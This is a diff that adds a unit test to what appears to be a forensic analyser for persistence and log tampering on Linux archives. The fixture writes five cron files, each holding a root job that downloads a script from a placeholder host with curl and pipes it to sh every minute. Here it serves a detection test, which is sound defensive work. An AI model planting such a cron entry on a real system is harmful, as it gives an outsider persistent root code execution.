@@ -165,6 +165,13 @@ class Rules(unittest.TestCase):
         r = self.result({"data/rootfs/var/log/auth.log": "", "data/rootfs/var/log/auth.log.1": line + "\n"}, {"data/rootfs/var/log/auth.log": line + "\n"})
         self.assertEqual(self.rules(r, "HIDE-01"), [])
 
+    def test_recent_changes_alone_never_mean_compromise_without_a_clean_snapshot(self):
+        t = utc(2026, 3, 1, 11)
+        files = {f"data/rootfs/etc/cron.d/j{i}": "* * * * * root curl http://x.invalid | sh\n" for i in range(5)}
+        files["data/files/watched.meta"] = "".join(meta(f"/etc/cron.d/j{i}", mtime=t, ctime=t) for i in range(5))
+        r = analyse(archive(files), None)
+        self.assertEqual((r.verdict, len(self.rules(r, "PERSIST-01"))), ("review", 5))
+
     def test_change_is_credited_to_the_session_that_contains_it(self):
         old = LOGIN.format(t="09:00:00", pid=1, how="publickey", user="ana", ip="192.0.2.1") + "\n"
         end = "2026-03-01T{t}+00:00 test01 sshd[{pid}]: pam_unix(sshd:session): session closed for user {user}\n"
